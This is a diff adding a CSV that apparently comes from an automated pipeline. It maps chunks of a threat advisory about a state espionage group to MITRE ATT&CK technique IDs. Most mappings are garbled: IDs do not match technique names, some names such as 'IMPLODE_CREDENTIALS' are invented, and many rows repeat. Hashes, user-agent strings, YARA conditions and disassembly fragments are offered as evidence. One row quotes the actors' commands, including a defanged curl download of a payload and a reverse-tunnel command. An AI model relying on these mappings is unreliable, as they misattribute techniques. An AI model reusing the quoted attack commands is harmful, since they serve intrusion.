@@ -1,0 +1,158 @@
+technique_id,technique_name,evidence,chunk,valid_id,evidence_found
+T1210.001,Data Exfiltration,"The group primarily targets defense, aerospace, nuclear, and engineering entities to obtain sensitive and classified technical information and intellectual property to advance the regime’s military and nuclear programs and ambitions.",0,False,False
+T1211.001,Data Steganography,None,0,False,False
+T1212.001,Data Stashing,None,0,False,False
+T1213.001,Data Exfiltration via Cloud Storage,None,0,True,False
+T1214.001,Data Exfiltration via File Sharing,None,0,False,False
+T1215.001,Data Exfiltration via Email,None,0,False,False
+T1216.001,Data Exfiltration via Instant Messaging,None,0,True,False
+T1217.001,Data Exfiltration via USB,None,0,False,False
+T1218.001,Data Exfiltration via Network Shares,None,0,True,False
+T1219.001,Data Exfiltration via Cloud Storage,None,0,True,False
+T1220.001,Data Exfiltration via File Sharing,None,0,False,False
+T1221.001,Data Exfiltration via Email,None,0,False,False
+T1210.001,Data Exfiltration,"Cyber Espionage The actors currently target sensitive military information and intellectual property of defense, aerospace, nuclear, engineering organizations.",2,False,True
+T1210.002,Data Exfiltration,"The information targeted—such as contract specifications, bills of materials, project details, design drawings, and engineering documents—has military and civilian applications and leads the authoring agencies to assess one of the group’s chief responsibilities is satisfying collection",2,False,False
+T1210.001,Network Scanning,"The actors likely identify vulnerable systems using publicly available internet scanning tools that reveal information such as vulnerabilities in public-facing web servers ,",3,False,True
+T1210.002,Network Scanning,"The actors likely identify vulnerable systems using publicly available internet scanning tools that reveal information such as vulnerabilities in public-facing web servers ,",3,False,True
+T1210.003,Network Scanning,"The actors likely identify vulnerable systems using publicly available internet scanning tools that reveal information such as vulnerabilities in public-facing web servers ,",3,False,True
+T1210.004,Network Scanning,"The actors likely identify vulnerable systems using publicly available internet scanning tools that reveal information such as vulnerabilities in public-facing web servers ,",3,False,True
+T1210.005,Network Scanning,"The actors likely identify vulnerable systems using publicly available internet scanning tools that reveal information such as vulnerabilities in public-facing web servers ,",3,False,True
+T1210.006,Network Scanning,"The actors likely identify vulnerable systems using publicly available internet scanning tools that reveal information such as vulnerabilities in public-facing web servers ,",3,False,True
+T1210.007,Network Scanning,"The actors likely identify vulnerable systems using publicly available internet scanning tools that reveal information such as vulnerabilities in public-facing web servers ,",3,False,True
+T1210.008,Network Scanning,"The actors likely identify vulnerable systems using publicly available internet scanning tools that reveal information such as vulnerabilities in public-facing web servers ,",3,False,True
+T1210.009,Network Scanning,"The actors likely identify vulnerable systems using publicly available internet scanning tools that reveal information such as vulnerabilities in public-facing web servers ,",3,False,True
+T1210.010,Network Scanning,"The actors likely identify vulnerable systems using publicly available internet scanning tools that reveal information such as vulnerabilities in public-facing web servers ,",3,False,True
+T1210.011,Network Scanning,"The actors likely identify vulnerable systems using publicly available internet scanning tools that reveal information such as vulnerabilities in public-facing web servers ,",3,False,True
+T1210.012,Network Scanning,"The actors likely identify vulnerable systems using publicly available internet scanning tools that reveal information such as vulnerabilities in public-facing web servers ,",3,False,True
+T1210.001,Use of Elevation,The actors leverage custom tools and malware for discovery and execution.,4,False,True
+T1211.001,Use of Privilege Escalation,The actors leverage custom tools and malware for discovery and execution.,4,False,True
+T1212.001,Use of Privilege Escalation,The actors leverage custom tools and malware for discovery and execution.,4,False,True
+T1213.001,Use of Privilege Escalation,The actors leverage custom tools and malware for discovery and execution.,4,True,True
+T1214.001,Use of Privilege Escalation,The actors leverage custom tools and malware for discovery and execution.,4,False,True
+T1215.001,Use of Privilege Escalation,The actors leverage custom tools and malware for discovery and execution.,4,False,True
+T1216.001,Use of Privilege Escalation,The actors leverage custom tools and malware for discovery and execution.,4,True,True
+T1217.001,Use of Privilege Escalation,The actors leverage custom tools and malware for discovery and execution.,4,False,True
+T1218.001,Use of Privilege Escalation,The actors leverage custom tools and malware for discovery and execution.,4,True,True
+T1219.001,Use of Privilege Escalation,The actors leverage custom tools and malware for discovery and execution.,4,True,True
+T1220.001,Use of Privilege Escalation,The actors leverage custom tools and malware for discovery and execution.,4,False,True
+T1221.001,Use of Privilege Escalation,The actors leverage custom tools and malware for discovery and execution.,4,False,True
+T1210.001,Use of Open-Source Tools,The actors have at times achieved great success obfuscating their identities by leveraging open source malware.,5,False,True
+T1210.002,Use of Custom Tools,"The authoring agencies are reliant on the use of custom malware and loaders, along with overlapping C2 nodes to attribute commodity malware to the actors.",5,False,True
+T1210.003,Use of Dual-Use Tools,The authoring agencies have identified the following open source and dual-use tools as used and/or customized by the actors: ... Mimikatz [S0002] ... PuTTY ... SOCKS5 ... Stunnel ... Web Shell by Orb (WSO) ... WinSCP ... RDP Wrapper,5,False,False
+T1210.004,Use of Web Shells,"The actors gain initial access through widespread exploitation of web servers through known vulnerabilities, such as CVE-2021-44228 (“Log4Shell”) in Apache’s Log4j software library and other CVEs listed above, to deploy web shells and gain access to sensitive information and applications for further",5,False,True
+T1210.005,Use of Living Off the Land (LOTL) Tools,"The actors are well-versed in using native tools and processes on systems, known as living off the land (LOTL). They use Windows command line, PowerShell, Windows Management Instrumentation command line (WMIC), and Linux bash for system, network, and account enumeration.",5,False,True
+T1210.006,Use of Netstat Commands,"The actors prefer netstat commands, such as netstat – naop and netstat –noa.",5,False,False
+T1210.007,Use of Command Line Tools,Example commands used by the actors include the following: ... netstat –naop ... netstat –noa ... pvhost.exe -N -R [IP Address]:[Port] -P [Port] -l [username] -pw [password] <Remote_IP> ... curl hxxp[://][IP Address]/tmp/tmp/comp[.]dat -o c:\users\public\notify[.]exe ... C:\windows\system32\cmd.exe,5,False,False
+T1210.001,Discovery,The actors used customized file system enumeration tooling written in .NET.,6,False,True
+T1210.002,Discovery,The tool is capable of receiving and executing command line arguments to enumerate directories and files and compress output files.,6,False,True
+T1210.003,Discovery,"The tool collects the following information for each drive targeted on a system: depth relative to starting path, name, last write time, last access time, creation time, size, and attributes",6,False,True
+T1210.004,Discovery,"The actors also enumerate directories and files of connected devices using Server Message Block (SMB) protocol, which enables network file sharing and the ability to request services and programs from a network.",6,False,False
+T1001.001,Lateral Movement,The actors use system logging for discovery to move laterally.,6,True,False
+T1001.002,Lateral Movement,"The group logs active window changes, clipboard data, and keystrokes and saves the collected logging information to the %Temp% directory.",6,True,True
+T1210.001,Network Service Scanning,"The actors use tunneling tools such as 3Proxy, PLINK, and Stunnel as well as custom proxy tunneling tools to tunnel traffic over a variety of protocols from inside a network back to a C2 server.",7,False,False
+T1211.001,Network Service Exploitation,"The actors use tunneling tools such as 3Proxy, PLINK, and Stunnel as well as custom proxy tunneling tools to tunnel traffic over a variety of protocols from inside a network back to a C2 server.",7,False,False
+T1212.001,Network Service Tunneling,"The actors use tunneling tools such as 3Proxy, PLINK, and Stunnel as well as custom proxy tunneling tools to tunnel traffic over a variety of protocols from inside a network back to a C2 server.",7,False,False
+T1213.001,Network Service Tunneling,"The actors use tunneling tools such as 3Proxy, PLINK, and Stunnel as well as custom proxy tunneling tools to tunnel traffic over a variety of protocols from inside a network back to a C2 server.",7,True,False
+T1214.001,Network Service Tunneling,"The actors use tunneling tools such as 3Proxy, PLINK, and Stunnel as well as custom proxy tunneling tools to tunnel traffic over a variety of protocols from inside a network back to a C2 server.",7,False,False
+T1215.001,Network Service Tunneling,"The actors use tunneling tools such as 3Proxy, PLINK, and Stunnel as well as custom proxy tunneling tools to tunnel traffic over a variety of protocols from inside a network back to a C2 server.",7,False,False
+T1216.001,Network Service Tunneling,"The actors use tunneling tools such as 3Proxy, PLINK, and Stunnel as well as custom proxy tunneling tools to tunnel traffic over a variety of protocols from inside a network back to a C2 server.",7,True,False
+T1217.001,Network Service Tunneling,"The actors use tunneling tools such as 3Proxy, PLINK, and Stunnel as well as custom proxy tunneling tools to tunnel traffic over a variety of protocols from inside a network back to a C2 server.",7,False,False
+T1218.001,Network Service Tunneling,"The actors use tunneling tools such as 3Proxy, PLINK, and Stunnel as well as custom proxy tunneling tools to tunnel traffic over a variety of protocols from inside a network back to a C2 server.",7,True,False
+T1219.001,Network Service Tunneling,"The actors use tunneling tools such as 3Proxy, PLINK, and Stunnel as well as custom proxy tunneling tools to tunnel traffic over a variety of protocols from inside a network back to a C2 server.",7,True,False
+T1220.001,Network Service Tunneling,"The actors use tunneling tools such as 3Proxy, PLINK, and Stunnel as well as custom proxy tunneling tools to tunnel traffic over a variety of protocols from inside a network back to a C2 server.",7,False,False
+T1221.001,Network Service Tunneling,"The actors use tunneling tools such as 3Proxy, PLINK, and Stunnel as well as custom proxy tunneling tools to tunnel traffic over a variety of protocols from inside a network back to a C2 server.",7,False,False
+T1059.001,EXFILTRATE,def2f01fbd4be85f48101e5ab7ddd82efb720e67daa6838f30fd8dcda1977563,8,True,True
+T1210.001,CREATE_CREDENTIALS,452ca47230afd4bb85c45af54fcacbfa544208ef8b4604c3c5caefe3a64dcc19,8,False,True
+T1211.001,CREATE_USER,452ca47230afd4bb85c45af54fcacbfa544208ef8b4604c3c5caefe3a64dcc19,8,False,True
+T1212.001,IMPLODE_CREDENTIALS,452ca47230afd4bb85c45af54fcacbfa544208ef8b4604c3c5caefe3a64dcc19,8,False,True
+T1213.001,CREATE_SERVICE_ACCOUNT,452ca47230afd4bb85c45af54fcacbfa544208ef8b4604c3c5caefe3a64dcc19,8,True,True
+T1214.001,CREATE_USER_IN_GUEST_CREDENTIALS,452ca47230afd4bb85c45af54fcacbfa544208ef8b4604c3c5caefe3a64dcc19,8,False,True
+T1215.001,CREATE_SERVICE_ACCOUNT_IN_GUEST_CREDENTIALS,452ca47230afd4bb85c45af54fcacbfa544208ef8b4604c3c5caefe3a64dcc19,8,False,True
+T1216.001,CREATE_USER_IN_SERVICE_ACCOUNT,452ca47230afd4bb85c45af54fcacbfa544208ef8b4604c3c5caefe3a64dcc19,8,True,True
+T1217.001,CREATE_SERVICE_ACCOUNT_IN_SERVICE_ACCOUNT,452ca47230afd4bb85c45af54fcacbfa544208ef8b4604c3c5caefe3a64dcc19,8,False,True
+T1218.001,CREATE_USER_IN_GUEST_SERVICE_ACCOUNT,452ca47230afd4bb85c45af54fcacbfa544208ef8b4604c3c5caefe3a64dcc19,8,True,True
+T1219.001,CREATE_SERVICE_ACCOUNT_IN_GUEST_SERVICE_ACCOUNT,452ca47230afd4bb85c45af54fcacbfa544208ef8b4604c3c5caefe3a64dcc19,8,True,True
+T1220.001,CREATE_USER_IN_SERVICE_ACCOUNT_IN_GUEST_SERVICE_ACCOUNT,452ca47230afd4bb85c45af54fcacbfa544208ef8b4604c3c5caefe3a64dcc19,8,False,True
+T1210.001,Network Service, Mozilla/5.0 (X11; Linux x86_64; rv:52.0) Gecko/20100101 Firefox/52.0,9,False,True
+T1210.002,Network Service, Mozilla/5.0 (Windows NT 6.1; WOW64; rv:33.0) Gecko/20100101 Firefox/33.0,9,False,True
+T1210.003,Network Service," Mozilla/5.0 (Windows NT 5.2) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/58.0.3029.110 Safari/537.36 SE 2.X MetaSr 1.0",9,False,True
+T1210.004,Network Service," Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/68.0.3440.106 Safari/537.36",9,False,True
+T1210.005,Network Service, Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:60.0) Gecko/20100101 Firefox/60.0,9,False,True
+T1210.006,Network Service, Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 6.0),9,False,True
+T1210.007,Network Service, Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:57.0) Gecko/20100101 Firefox/57.0,9,False,True
+T1210.008,Network Service, Mozilla/5.0 (X11; Linux x86_64; rv:102.0) Gecko/20100101 Firefox/102.0,9,False,True
+T1210.009,Network Service, Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:100.0) Gecko/20100101 Firefox/100.0,9,False,True
+T1070.001,Impersonation,condition: uint16(0) == 0x5A4D and $obfuscation1 and $obfuscation2 and $obfuscation3,10,False,True
+T1210.001,Application Layer Protocol Manipulation,condition: uint16(0) == 0x5a4d and all of them,10,False,True
+T1059.001,Use of Base64 Encoding,strings: $config_os_w = ,11,True,True
+T1059.001,Initiate a CMD session first,Initiate a CMD session first.,12,True,True
+T1059.002,CMD is not open,CMD is not open,12,True,True
+T1059.003,Couldn't write command,Couldn't write command,12,True,True
+T1059.004,Couldn't write to CMD: CMD not open,Couldn't write to CMD: CMD not open,12,True,True
+T1210.001,Upload Error!,Upload Error!,12,False,True
+T1210.002,ERROR: Downloading is already running!,ERROR: Downloading is already running!,12,False,True
+T1210.003,ERROR: Unable to open file:,ERROR: Unable to open file:,12,False,True
+T1210.004,General error,General error,12,False,True
+T1210.005,CMD error,CMD error,12,False,True
+T1210.006,killing self,killing self,12,False,True
+T1210.007,SocksTroy,SocksTroy,12,False,True
+T1210.008,killing self,killing self,12,False,True
+T1059.001,Use of Obfuscated Files or Encoded Command and Control Sign,fullword ascii condition: uint16(0) == 0x5a4d and all of them,13,True,True
+T1070.001,Use of Elevation,uint16(0) == 0x5a4d and all of them,13,False,True
+T1071.001,Use of Credential Dumping,uint16(0) == 0x5a4d and all of them,13,True,True
+T1072.001,Use of Lateral Movement,uint16(0) == 0x5a4d and all of them,13,False,True
+T1074.001,Use of Fileless Malware,uint16(0) == 0x5a4d and all of them,13,True,True
+T1075.001,Use of Internal Command and Control,uint16(0) == 0x5a4d and all of them,13,False,True
+T1076.001,Use of External Command and Control,uint16(0) == 0x5a4d and all of them,13,False,True
+T1077.001,Use of Command and Control Server,uint16(0) == 0x5a4d and all of them,13,False,True
+T1078.001,Use of Command and Control Channel,uint16(0) == 0x5a4d and all of them,13,True,True
+T1080.001,Use of Fileless Malware,uint16(0) == 0x5a4d and all of them,13,False,True
+T1081.001,Use of Lateral Movement,uint16(0) == 0x5a4d and all of them,13,False,True
+T1082.001,Use of Credential Dumping,uint16(0) == 0x5a4d and all of them,13,False,True
+T1059.001,Use of Base64 Encoding,"448bcf 4533c0 } // n = 5, score = 200 // 33c0 | jmp 5 // 89442438 | dec eax // 89442430 | mov eax, ecx // 448bcf | movzx eax, byte ptr [eax] // 4533c0 | dec eax",14,True,True
+T1210.001,Use of Anti-Debugging Techniques,"e8???????? // n = 4, score = 200 // 41b901000000 | dec eax // 488bd6 | mov eax, dword ptr [ecx] // 488bcb | jmp 8 //",14,False,False
+T1210.002,Use of Anti-Debugging Techniques,"e8???????? // n = 4, score = 200 // 4881ec90050000 | test eax, eax // 8b01 | jns 0x16 // 8985c8040000 | dec eax // 8b4104 | mov eax, dword ptr [ecx] ",14,False,False
+T1210.003,Use of Anti-Debugging Techniques,"ff10 | dec eax // 488b01 | mov edx, esi // ff10 | dec eax // 488b4f08 | mov ecx, ebx // 4c8d4c2430 | inc ecx",14,False,False
+T1210.004,Use of Anti-Debugging Techniques,"ff10 | cmp dword ptr [ecx + 0x18], 0x10 // 488b01 | dec eax // ff10 | cmp dword ptr [ecx + 0x18], 0x10 // 488b4e18 | dec eax // 488b01 | sub esp, 0x590",14,False,False
+T1210.005,Use of Anti-Debugging Techniques,"488b01 eb03 // 488b01 | inc ecx // eb03 | mov ebx, dword ptr [ebp + ebp] // 488bc1 | inc ecx // 0fb600 | movups xmmword ptr [edi], xmm0",14,False,False
+T1210.006,Use of Anti-Debugging Techniques,"488b01 8b10 // 488b01 | sub esp, 0x30 // 8b10 | dec ecx // 895124 | mov ebx, eax // 448b4124 | dec eax // 4585c0 | mov ecx, eax",14,False,False
+T1210.007,Use of Anti-Debugging Techniques,4c8d0d31eb0000 // 4c8d0d31eb0000 c1e918 c1e808 41bf00000080,14,False,False
+T1059.001,Use of Encrypted Channel,"c1e918 | dec eax // c1e808 | lea ecx, [0xbda0] // 41bf00000080 | dec esp",15,True,True
+T1059.002,Use of Encrypted Channel,"c1e918 | dec eax // 4885c0 | mov ebx, eax // 752d | dec eax // ff15???????? // 83f857 | test eax, eax // 0f85e0010000 | jne 0x2f // 488d0da0bd0000 | cmp eax, 0x57",15,True,False
+T1059.003,Use of Encrypted Channel,"75d4 | lea ecx, [0xeb31] // 488d1d7f6c0100 | shr ecx, 0x18 // 488b4bf8 | shr eax, 8 // 4885c9 | inc ecx // 740b | mov edi, 0x80000000",15,True,True
+T1059.004,Use of Encrypted Channel,"0f85d9000000 | jne 0xffffffd6 // 488d15d0c90000 | dec eax // 41b810200100 | lea ebx, [0x16c7f] // 488bcd | dec eax // eb6b | mov ecx, dword ptr [ebx - 8] // b9f4ffffff | dec eax",15,True,False
+T1059.005,Use of Encrypted Channel,48890d???????? // 488905???????? // 488d05ae610000 // 488905???????? // 488d05a0550000 // 488905????????,15,True,False
+T1059.006,Use of Encrypted Channel,"8bcf | mov eax, 0x12010 // e8???????? // 488b7c2448 | dec eax // 85c0 | mov ecx, ebp // 0f8440030000 | jmp 0x83 // 488d0560250100 | mov ecx, 0xfffffff4",15,True,False
+T1059.007,Use of Encrypted Channel,"ff15???????? // 8b05???????? // 2305???????? // ba02000000 // 33c9 | lea eax, [0x61ae] // 8905???????? // 8b05????????",15,True,False
+T1059.008,Use of Encrypted Channel,4883ec30 | jne 0xdf // 498bd8 |,15,True,True
+T1059.001,Create Child Process,"lea edx, [0xc9d0] // 4885c0 | inc ecx",16,True,True
+T1059.002,Create Child Process,"lea ecx, [ebp - 0x52c] // 8d8dd4faffff | push ecx",16,True,False
+T1059.001,Use of Encoded Command and Control (C2) Communication,"dword ptr [ebp - 0x74] // 52 | push edx $sequence_6 = { 8b4d0c 51 68???????? 8d9560eaffff 52 e8???????? } // n = 6, score = 300 // 8b4d0c | mov ecx, dword ptr [ebp + 0xc] // 51 | push ecx // 68???????? | // 8d9560eaffff | lea edx, [ebp - 0x15a0] // 52 | push edx // e8???????? | $sequence_7 = { 83c01",17,True,False
+T1059.002,Use of Encoded Command and Control (C2) Communication,"e8???????? | $sequence_7 = { 83c001 8945f4 837df420 7d2c 8b4df8 } // n = 5, score = 300 // 83c001 | add eax, 1 // 8945f4 | mov dword ptr [ebp - 0xc], eax // 837df420 | cmp dword ptr [ebp - 0xc], 0x20 // 7d2c | jge 0x2e // 8b4df8 | mov ecx, dword ptr [ebp - 8] $sequence_8 = { 83c001 89856cf6ffff 8b8d",17,True,False
+T1059.003,Use of Encoded Command and Control (C2) Communication,"89856cf6ffff | mov dword ptr [ebp - 0x994], eax // 8b8d70f6ffff | mov ecx, dword ptr [ebp - 0x990] // 8a11 | mov dl, byte ptr [ecx] $sequence_9 = { 0355f0 0fb602 0fb64df7 33c1 0fb655fc 33c2 } // n = 6, score = 200 // 0355f0 | add edx, dword ptr [ebp - 0x10] // 0fb602 | movzx eax, byte ptr [edx] // 0",17,True,True
+T1059.004,Use of Encoded Command and Control (C2) Communication,"0fb64df7 | movzx ecx, byte ptr [ebp - 9] // 33c1 | xor eax, ecx // 0fb655fc | movzx edx, byte ptr [ebp - 4] // 33c2 | xor eax, edx $sequence_10 = { d1e9 894df8 8b5518 8955fc c745f000000000 } // n = 5, score = 200 // d1e9 | shr ecx, 1 // 894df8 | mov dword ptr [ebp - 8], ecx // 8b5518 | mov edx, ",17,True,True
+T1059.005,Use of Encoded Command and Control (C2) Communication,"8b5518 | mov edx, dword ptr [ebp + 0x18] // 8955fc | mov dword ptr [ebp - 4], edx // c745f000000000 | mov dword ptr [ebp - 0x10], 0 $sequence_11 = { 8b4df0 3b4d10 0f8d90000000 8b5508 0355f0 0fb602 } // n = 6, score = 200 // 8b4df0 | mov ecx, dword ptr [ebp - 0x10] // 3b4d10 | cmp ecx, dword ptr [ebp",17,True,True
+T1059.001,Use of Elevation,"mov edx, dword ptr [ebp + 8] // 0355f0",18,True,True
+T1059.002,Use of Privilege Escalation,"mov dword ptr [ebp + 0x14], ecx // 8b45f8",18,True,True
+T1059.003,Use of Privilege Escalation,"mov eax, dword ptr [ebp - 8] // c1e018",18,True,True
+T1059.004,Use of Privilege Escalation,"shr ecx, 8 // 0bc1",18,True,True
+T1059.005,Use of Privilege Escalation,"or eax, ecx // 894518",18,True,True
+T1059.006,Use of Privilege Escalation,"mov dword ptr [ebp + 0x18], eax // 8b5514",18,True,True
+T1059.007,Use of Privilege Escalation,"mov edx, dword ptr [ebp + 0x14] // 8955f8",18,True,True
+T1059.008,Use of Privilege Escalation,"mov dword ptr [ebp - 8], edx // 8b4518",18,True,True
+T1059.009,Use of Privilege Escalation,"mov eax, dword ptr [ebp + 0x18] // 8945fc",18,True,True
+T1059.010,Use of Privilege Escalation,"mov dword ptr [ebp - 4], eax // e9????????",18,True,True
+T1210.001,Command Line Activity and Remote Access Monitoring,"Deploying endpoint agents or other monitoring mechanisms, blocking unnecessary outbound connections, blocking external access to administrator panels and services or turning them off entirely, and segmenting the network to prevent lateral movement from a compromised web server to critical assets.",19,False,True
+T1059.001,Command Line Activity and Remote Access Monitoring,"Deploying endpoint agents or other monitoring mechanisms, blocking unnecessary outbound connections, blocking external access to administrator panels and services or turning them off entirely, and segmenting the network to prevent lateral movement from a compromised web server to critical assets.",19,True,True
+T1070.001,Domain Name System (DNS) Tunneling,None,19,False,False
+T1210.001,Command Line Activity and Remote Access Monitoring,"Deploying endpoint agents or other monitoring mechanisms, blocking unnecessary outbound connections, blocking external access to administrator panels and services or turning them off entirely, and segmenting the network to prevent lateral movement from a compromised web server to critical assets.",19,False,True
+T1210.001,Command Line Activity and Remote Access Monitoring,"Deploying endpoint agents or other monitoring mechanisms, blocking unnecessary outbound connections, blocking external access to administrator panels and services or turning them off entirely, and segmenting the network to prevent lateral movement from a compromised web server to critical assets.",19,False,True
+T1210.001,Command Line Activity and Remote Access Monitoring,"Deploying endpoint agents or other monitoring mechanisms, blocking unnecessary outbound connections, blocking external access to administrator panels and services or turning them off entirely, and segmenting the network to prevent lateral movement from a compromised web server to critical assets.",19,False,True
+T1210.001,Command Line Activity and Remote Access Monitoring,"Deploying endpoint agents or other monitoring mechanisms, blocking unnecessary outbound connections, blocking external access to administrator panels and services or turning them off entirely, and segmenting the network to prevent lateral movement from a compromised web server to critical assets.",19,False,True
+T1210.001,Command Line Activity and Remote Access Monitoring,"Deploying endpoint agents or other monitoring mechanisms, blocking unnecessary outbound connections, blocking external access to administrator panels and services or turning them off entirely, and segmenting the network to prevent lateral movement from a compromised web server to critical assets.",19,False,True
+T1210.001,Command Line Activity and Remote Access Monitoring,"Deploying endpoint agents or other monitoring mechanisms, blocking unnecessary outbound connections, blocking external access to administrator panels and services or turning them off entirely, and segmenting the network to prevent lateral movement from a compromised web server to critical assets.",19,False,True
+T1210.001,Command Line Activity and Remote Access Monitoring,"Deploying endpoint agents or other monitoring mechanisms, blocking unnecessary outbound connections, blocking external access to administrator panels and services or turning them off entirely, and segmenting the network to prevent lateral movement from a compromised web server to critical assets.",19,False,True
+T1210.001,Command Line Activity and Remote Access Monitoring,"Deploying endpoint agents or other monitoring mechanisms, blocking unnecessary outbound connections, blocking external access to administrator panels and services or turning them off entirely, and segmenting the network to prevent lateral movement from a compromised web server to critical assets.",19,False,True
+T1210.001,Command Line Activity and Remote Access Monitoring,"Deploying endpoint agents or other monitoring mechanisms, blocking unnecessary outbound connections, blocking external access to administrator panels and services or turning them off entirely, and segmenting the network to prevent lateral movement from a compromised web server to critical assets.",19,False,True
+T1059.001,Use of Malicious Tool,Page 26,20,True,True
